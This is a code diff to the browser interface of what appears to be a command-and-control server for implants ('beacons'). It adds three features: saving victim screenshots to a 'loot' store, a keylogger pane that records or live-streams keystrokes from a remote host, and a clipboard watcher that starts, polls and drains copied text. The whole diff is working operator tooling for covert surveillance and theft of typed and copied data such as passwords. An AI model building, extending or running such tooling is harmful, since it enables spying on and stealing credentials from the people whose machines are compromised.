@@ -3382,6 +3382,29 @@ function stScreenPane(agentId) {
     el("option", { value: "5000" }, "every 5s"));
   iv.value = "2000";
   const st = { live: false, frames: 0, fails: 0, timer: null };
+  const lootName = el("input", { placeholder: "loot name (blank = auto)" });
+  const saveBtn = el("button", { class: "btn", onclick: () => { saveLoot(); } }, "save frame to loot");
+  async function saveLoot() {
+    if (!st.lastBytes || !st.lastBytes.length) {
+      status.textContent = "grab a frame first \u2014 nothing to save yet";
+      return;
+    }
+    const bytes = st.lastBytes;
+    const ext = bytes[0] === 0x42 && bytes[1] === 0x4d ? "bmp"
+      : bytes[0] === 0x89 && bytes[1] === 0x50 ? "png"
+      : bytes[0] === 0xff && bytes[1] === 0xd8 ? "jpg"
+      : bytes[0] === 0x47 && bytes[1] === 0x49 ? "gif" : "bin";
+    const stamp = new Date().toISOString().replace(/[:.]/g, "-").slice(0, 19);
+    const name = lootName.value.trim()
+      || ("screen-" + String(agentId).slice(0, 8) + "-" + stamp + "." + ext);
+    status.textContent = "saving " + name + " (" + stHuman(bytes.length) + ")\u2026";
+    try {
+      const r = await artCall("artifact.put", { name,
+        data: { base64: stB64(bytes), bytes: bytes.length }, eof: true });
+      if (r && r.ok === false) throw new Error(r.error || "the store refused it");
+      status.textContent = "saved to loot as " + name + " \u00b7 " + stHuman(bytes.length);
+    } catch (e) { status.textContent = "save failed: " + e.message; }
+  }
   const liveBtn = el("button", { class: "btn primary", onclick: () => {
     if (st.live) { stop(); return; }
     st.live = true; st.fails = 0; liveBtn.textContent = "■ stop";
@@ -3402,6 +3425,7 @@ function stScreenPane(agentId) {
       if (!url) throw new Error("frame is " + stHuman(r.bytes.length)
         + " but not PNG/JPEG/GIF or BMP 24/32 — pull it with Files → download instead");
       img.src = url; img.style.display = "block";
+      st.lastBytes = r.bytes;
       st.frames++; st.fails = 0;
       status.textContent = "frame " + st.frames + " · " + stHuman(r.bytes.length)
         + " · " + new Date().toLocaleTimeString() + " · task " + r.tid;
@@ -3423,11 +3447,12 @@ function stScreenPane(agentId) {
     el("div", { class: "body" },
       el("div", { class: "row", style: "margin-bottom:8px" },
         el("button", { class: "btn", onclick: () => { grab(); } }, "grab one frame"),
-        liveBtn, iv, status),
+        liveBtn, iv, lootName, saveBtn, status),
       img,
       el("div", { class: "sub", style: "margin-top:6px" },
         "One screenshot task per frame; the cadence is bounded by the beacon's sleep. "
-        + "BMP frames are decoded to PNG in the browser.")));
+        + "BMP frames are decoded to PNG in the browser. A grabbed frame can be "
+        + "saved to the loot store as-is \u2014 the implant's own bytes, unmodified.")));
 }
 
 function stRegistryPane(agentId) {
@@ -3467,6 +3492,155 @@ function stRegistryPane(agentId) {
       el("div", { class: "sub", style: "margin-top:6px" },
         "Windows registry reads. A blank value describes the whole key; name one to read it alone."),
       out));
+}
+
+// Keylogger and clipboard watch, the two senses that run on a timer.
+//
+// The beacon owns the key logger: `keylog.file` appends to a file on the
+// host for a bounded window and its task answers at once, so the pane
+// waits the window out and reads the file back with `cat`; `keylog`
+// streams, and the server appends each partial chunk to the task's
+// output (AppendTaskOutput -> task.get's `out`), so polling the task
+// shows the capture grow while it runs.  The clipboard watcher is
+// task-shaped throughout: start/stop flip it on the host, poll drains
+// the queue it filled, status reports both without touching either.
+
+function stKeylogPane(agentId) {
+  const out = el("pre", { class: "out", style: "display:none;max-height:300px;overflow:auto" });
+  const status = el("span", { class: "sub" },
+    "the beacon's own key logger; captures are bounded windows, not open-ended taps");
+  const secs = el("input", { placeholder: "seconds" });
+  secs.value = "30";
+  const pathIn = el("input", { placeholder: "file path on host" });
+  pathIn.value = "keylog.txt";
+  const show = (label, text) => {
+    out.style.display = "block";
+    out.textContent = label + "\n" + (text || "(nothing captured)");
+  };
+  const recordFile = async () => {
+    const s = Math.max(1, Math.min(600, Number(secs.value) || 30));
+    const path = pathIn.value.trim() || "keylog.txt";
+    status.textContent = "starting recorder for " + s + "s → " + path + "…";
+    try {
+      const r = await stTask(agentId, "keylog.file", { path, seconds: s });
+      status.textContent = "recording… " + s + "s · task " + r.tid;
+      await stWait(s * 1000);
+      const c = await stTask(agentId, "cat", { path, limit: 262144 });
+      show("keylog.file · " + path + " · task " + r.tid, c.text);
+      status.textContent = "done — the file keeps appending across runs";
+    } catch (e) { status.textContent = "error: " + e.message; }
+  };
+  let streaming = false;
+  const streamLive = async () => {
+    if (streaming) {
+      status.textContent = "already streaming; stop watching ends the watch";
+      return;
+    }
+    const s = Math.max(5, Math.min(900, Number(secs.value) || 60));
+    streaming = true;
+    out.style.display = "block"; out.textContent = "";
+    status.textContent = "streaming " + s + "s — chunks append server-side as they arrive";
+    try {
+      const tid = await stRun(agentId, "keylog", { seconds: s });
+      const t0 = Date.now();
+      while (streaming && Date.now() - t0 < (s + 45) * 1000) {
+        const r = await api("/api/command", { body: { command: "result", rpc: "task.get",
+          args: { task_id: tid } } });
+        const d = (r && r.data) || {};
+        const text = stOutText(d);
+        if (text) out.textContent = text;
+        const state = String(d.state || "").toLowerCase();
+        if (state === "done" || state === "failed" || state === "dead" || state === "error") {
+          status.textContent = "stream ended (" + state + ") · task " + tid;
+          streaming = false;
+          return;
+        }
+        await stWait(2000);
+      }
+      streaming = false;
+      status.textContent = "watching stopped" + (out.textContent ? "" : " (nothing captured yet)");
+    } catch (e) {
+      streaming = false;
+      status.textContent = "error: " + e.message;
+    }
+  };
+  return panel("keylogger",
+    el("div", { class: "body" },
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        secs,
+        el("button", { class: "btn", onclick: recordFile }, "record to file"),
+        el("button", { class: "btn primary", onclick: () => { streamLive(); } }, "stream live"),
+        el("button", { class: "btn", onclick: () => { streaming = false; status.textContent = "watching stopped"; } }, "stop watching")),
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        pathIn,
+        el("span", { class: "sub" }, "file mode appends on the host; read back after the window")),
+      status, out));
+}
+
+function stClipboardPane(agentId) {
+  const log = el("div", {});
+  const iv = el("input", { placeholder: "interval ms" });
+  iv.value = "1000";
+  const status = el("span", { class: "sub" },
+    "watcher idle — start it, copy something on the host, then poll");
+  const entries = [];
+  let auto = false, timer = null;
+  function renderLog() {
+    log.replaceChildren();
+    if (!entries.length) {
+      log.append(el("div", { class: "empty" }, "nothing drained yet"));
+      return;
+    }
+    for (const e of entries) {
+      const pre = el("pre", { class: "out", style: "max-height:160px;overflow:auto;margin-top:8px" });
+      pre.textContent = e;
+      log.append(pre);
+    }
+  }
+  async function act(action) {
+    status.textContent = action + "…";
+    try {
+      const args = { action };
+      if (action === "start") args.interval_ms = Math.max(100, Number(iv.value) || 1000);
+      const r = await stTask(agentId, "clipboard.watch", args);
+      const first = String(r.text || "").split("\n")[0];
+      status.textContent = (first || action) + " · task " + r.tid;
+      if (action === "poll") {
+        const bodyText = String(r.text || "").split("\n").slice(1).join("\n").trim();
+        if (bodyText) {
+          entries.push(new Date().toLocaleTimeString() + "\n" + bodyText);
+          while (entries.length > 50) entries.shift();
+          renderLog();
+        }
+      }
+    } catch (e) { status.textContent = "error: " + e.message; }
+  }
+  const autoBtn = el("button", { class: "btn", onclick: async () => {
+    if (auto) { stopAuto(); status.textContent = "auto-poll off"; return; }
+    auto = true; autoBtn.textContent = "■ stop auto";
+    const loop = async () => {
+      if (!auto) return;
+      await act("poll");
+      if (auto) timer = setTimeout(loop, 3000);
+    };
+    loop();
+  } }, "auto-poll");
+  function stopAuto() {
+    auto = false;
+    if (timer) { clearTimeout(timer); timer = null; }
+    autoBtn.textContent = "auto-poll";
+  }
+  renderLog();
+  return panel("clipboard watch",
+    el("div", { class: "body" },
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        iv,
+        el("button", { class: "btn", onclick: () => act("start") }, "start watcher"),
+        el("button", { class: "btn", onclick: () => act("poll") }, "poll now"),
+        autoBtn,
+        el("button", { class: "btn", onclick: () => { stopAuto(); act("stop"); } }, "stop watcher"),
+        el("button", { class: "btn", onclick: () => act("status") }, "status")),
+      status, log));
 }
 
 // Loot: what the team server's artifact store holds.  Every send rides the
@@ -4317,7 +4491,9 @@ VIEWS.agent = (view) => {
       stScreenPane(agentId),
       el("div", { class: "grid2", style: "margin-top:12px" },
         stShellPane(agentId), stElogPane(agentId)),
-      stRegistryPane(agentId));
+      stRegistryPane(agentId),
+      stKeylogPane(agentId),
+      stClipboardPane(agentId));
 
     const verbs = el("div", { class: "grid2", style: "margin-top:12px" },
       actionPanel("sleep", cmdForm("sleep", { rpc: "agents.sleep", prefill: { agent: agentId }, after: () => draw(agentId) })),
